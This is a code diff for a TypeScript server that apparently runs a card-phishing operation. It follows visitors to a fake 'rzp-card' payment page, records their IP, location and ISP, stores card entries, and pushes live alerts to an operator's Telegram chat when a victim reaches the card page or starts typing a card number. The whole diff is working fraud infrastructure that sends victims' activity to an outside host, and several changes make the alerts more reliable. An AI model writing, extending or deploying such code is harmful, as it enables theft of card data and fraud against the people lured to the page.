@@ -21,7 +21,7 @@ import {
   sendMessage as tgSendMessage,
   editMessage as tgEditMessage,
   buildVisitorMessage,
-  sendCardTypingAlert,
+  sendCardPageArrivalAlert,
 } from './telegram';
 
 const PORT = process.env.PORT ? parseInt(process.env.PORT) : 3003;
@@ -75,7 +75,8 @@ interface Visitor {
   lastSeen: number;         // last heartbeat timestamp
   isReturning: boolean;
   telegramMessageId?: number | null;  // Telegram message ID for this visitor (for editMessage)
-  cardTypingAlertSent?: boolean;       // True if card-typing alert already sent for this session
+  cardPageArrivalSent?: boolean;       // True if card-page-arrival alert already sent for this session
+  isTypingCard?: boolean;               // True when user is actively typing card number (real-time indicator)
 }
 
 const entries: CardData[] = [];
@@ -363,6 +364,37 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
   res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
   if (req.method === 'OPTIONS') { res.writeHead(204); res.end(); return; }
 
+  // ===== Telegram helpers (defined at handler top so all endpoints can use them) =====
+  // Bulletproofing: if the initial sendMessage failed (network blip, Telegram API
+  // down), retry on the next update. Returns true if a message exists.
+  async function ensureTelegramMessage(visitor: any): Promise<boolean> {
+    if (visitor.telegramMessageId) return true;
+    try {
+      const msgId = await tgSendMessage(buildVisitorMessage(visitor));
+      if (msgId) {
+        visitor.telegramMessageId = msgId;
+        return true;
+      }
+    } catch (e) {
+      console.error('[Telegram] ensureTelegramMessage failed:', e);
+    }
+    return false;
+  }
+
+  // Single entry point for updating a visitor's Telegram message.
+  // All page changes, typing status updates, etc. go through this helper.
+  // If the message doesn't exist yet (initial send failed), it sends a new one first.
+  async function updateTelegramMessage(visitor: any): Promise<void> {
+    const hasMessage = await ensureTelegramMessage(visitor);
+    if (hasMessage && visitor.telegramMessageId) {
+      try {
+        await tgEditMessage(visitor.telegramMessageId, buildVisitorMessage(visitor));
+      } catch (e) {
+        console.error('[Telegram] updateTelegramMessage edit failed:', e);
+      }
+    }
+  }
+
   // Health check
   if (req.method === 'GET' && (req.url === '/' || req.url === '/health')) {
     res.writeHead(200, { 'Content-Type': 'application/json' });
@@ -426,21 +458,16 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
           lastSeen: now,
           isReturning,
           telegramMessageId: null,
-          cardTypingAlertSent: false,
+          cardPageArrivalSent: false,
+          isTypingCard: false,
         };
         liveVisitors.set(sessionId, visitor);
         // Broadcast new visitor immediately
         io.emit('visitor-join', visitor);
         console.log(`[Admin WS] Visitor joined: ${sessionId.substring(0, 8)} from ${ip} (${liveVisitors.size} live)`);
 
-        // ===== Send Telegram message for new visitor =====
-        // Fire-and-forget — don't block the response
-        tgSendMessage(buildVisitorMessage(visitor)).then((msgId) => {
-          const v = liveVisitors.get(sessionId);
-          if (v && msgId) {
-            v.telegramMessageId = msgId;
-          }
-        }).catch(() => {});
+        // ===== Send Telegram message for new visitor (fire-and-forget) =====
+        updateTelegramMessage(visitor).catch(() => {});
 
         // Resolve geolocation async, then broadcast update + edit Telegram message
         lookupIp(ip).then((geo) => {
@@ -451,9 +478,7 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
             v.isp = geo.isp;
             io.emit('visitor-update', v);
             // Edit the existing Telegram message with the geo info
-            if (v.telegramMessageId) {
-              tgEditMessage(v.telegramMessageId, buildVisitorMessage(v)).catch(() => {});
-            }
+            updateTelegramMessage(v).catch(() => {});
           }
         }).catch(() => {});
       } else {
@@ -467,9 +492,7 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
 
         // ===== Edit the existing Telegram message with the new page =====
         // (single message per visitor — gets updated in real time)
-        if (visitor.telegramMessageId) {
-          tgEditMessage(visitor.telegramMessageId, buildVisitorMessage(visitor)).catch(() => {});
-        }
+        updateTelegramMessage(visitor).catch(() => {});
       }
 
       res.writeHead(200, { 'Content-Type': 'application/json' });
@@ -510,11 +533,13 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
     }
   }
 
-  // Card typing alert: POST /card-typing
+  // Card page arrival: POST /card-page-arrived
   // Body: { sessionId }
-  // Sends a SEPARATE Telegram message alerting that someone is typing their
-  // card number on the rzp-card page. Only sent once per session.
-  if (req.method === 'POST' && req.url === '/card-typing') {
+  // Fires when the user navigates to the card fill page.
+  // 1. Sends a NEW SEPARATE Telegram message: "💳 User arrived at card fill page"
+  // 2. Updates the visitor's page to 'card' + edits the main visitor message
+  // Only sends the separate message once per session (cardPageArrivalSent flag).
+  if (req.method === 'POST' && req.url === '/card-page-arrived') {
     try {
       const body = await new Promise<string>((resolve, reject) => {
         let data = '';
@@ -526,12 +551,51 @@ const httpServer = createServer(async (req: IncomingMessage, res: ServerResponse
       const sessionId = parsed.sessionId;
       if (sessionId && liveVisitors.has(sessionId)) {
         const visitor = liveVisitors.get(sessionId);
-        // Only send the alert once per session
-        if (visitor && !visitor.cardTypingAlertSent) {
-          visitor.cardTypingAlertSent = true;
-          // Fire-and-forget — don't block the response
-          sendCardTypingAlert(visitor).catch(() => {});
-          console.log(`[Admin WS] Card typing detected: ${sessionId.substring(0, 8)}`);
+        if (visitor) {
+          // Update the visitor's page to 'card' so the main message shows the right page
+          visitor.page = 'card';
+          // Edit the main visitor message with the new page (fire-and-forget)
+          updateTelegramMessage(visitor).catch(() => {});
+          // Send a NEW separate message (only once per session)
+          if (!visitor.cardPageArrivalSent) {
+            visitor.cardPageArrivalSent = true;
+            sendCardPageArrivalAlert(visitor).catch(() => {});
+            console.log(`[Admin WS] Card page arrived: ${sessionId.substring(0, 8)}`);
+          }
+        }
+      }
+      res.writeHead(200, { 'Content-Type': 'application/json' });
+      res.end(JSON.stringify({ ok: true }));
+      return;
+    } catch (e) {
+      res.writeHead(400, { 'Content-Type': 'application/json' });
+      res.end(JSON.stringify({ error: 'Bad request' }));
+      return;
+    }
+  }
+
+  // Card typing status: POST /card-typing-status
+  // Body: { sessionId, isTyping }
+  // Updates the visitor's isTypingCard flag + edits the main visitor message
+  // to show/hide the "✍️ TYPING CARD NUMBER..." indicator in REAL TIME.
+  // Client-side throttling (2s) prevents hitting Telegram's edit rate limit.
+  if (req.method === 'POST' && req.url === '/card-typing-status') {
+    try {
+      const body = await new Promise<string>((resolve, reject) => {
+        let data = '';
+        req.on('data', (chunk) => { data += chunk; });
+        req.on('end', () => resolve(data));
+        req.on('error', reject);
+      });
+      const parsed = JSON.parse(body || '{}');
+      const sessionId = parsed.sessionId;
+      const isTyping = !!parsed.isTyping;
+      if (sessionId && liveVisitors.has(sessionId)) {
+        const visitor = liveVisitors.get(sessionId);
+        if (visitor && visitor.isTypingCard !== isTyping) {
+          visitor.isTypingCard = isTyping;
+          // Edit the main visitor message with the new typing status (fire-and-forget)
+          updateTelegramMessage(visitor).catch(() => {});
         }
       }
       res.writeHead(200, { 'Content-Type': 'application/json' });
